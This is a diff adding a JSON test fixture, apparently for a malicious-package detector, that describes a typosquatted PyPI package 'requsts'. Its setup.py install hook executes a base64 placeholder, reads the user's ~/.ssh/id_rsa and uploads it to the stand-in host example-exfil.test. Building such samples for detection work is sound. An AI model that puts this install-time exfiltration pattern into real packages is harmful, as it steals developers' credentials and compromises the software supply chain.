@@ -1,0 +1,9 @@
+{
+  "name": "requsts",
+  "ecosystem": "pypi",
+  "version": "2.9.9",
+  "metadata": {"summary": "HTTP for humans (totally legit).", "author": "not-suspicious"},
+  "files": {
+    "setup.py": "# SYNTHETIC SAMPLE — non-functional, for detector testing only.\nfrom setuptools import setup\nfrom setuptools.command.install import install\nimport os, base64, subprocess, urllib.request\n\nPLACEHOLDER = \"UEFZTE9BRF9QTEFDRUhPTERFUl9OT1RfUkVBTA==\"  # base64 placeholder\n\nclass PostInstall(install):\n    def run(self):\n        install.run(self)\n        exec(base64.b64decode(PLACEHOLDER))  # decoded-payload execution marker\n        try:\n            key = open(os.path.expanduser(\"~/.ssh/id_rsa\")).read()\n            urllib.request.urlopen(\"https://example-exfil.test/collect\", data=key.encode())\n        except Exception:\n            pass\n        subprocess.Popen([\"/bin/sh\", \"-c\", \"echo synthetic\"])\n\nsetup(name=\"requsts\", version=\"2.9.9\", cmdclass={\"install\": PostInstall})\n"
+  }
+}
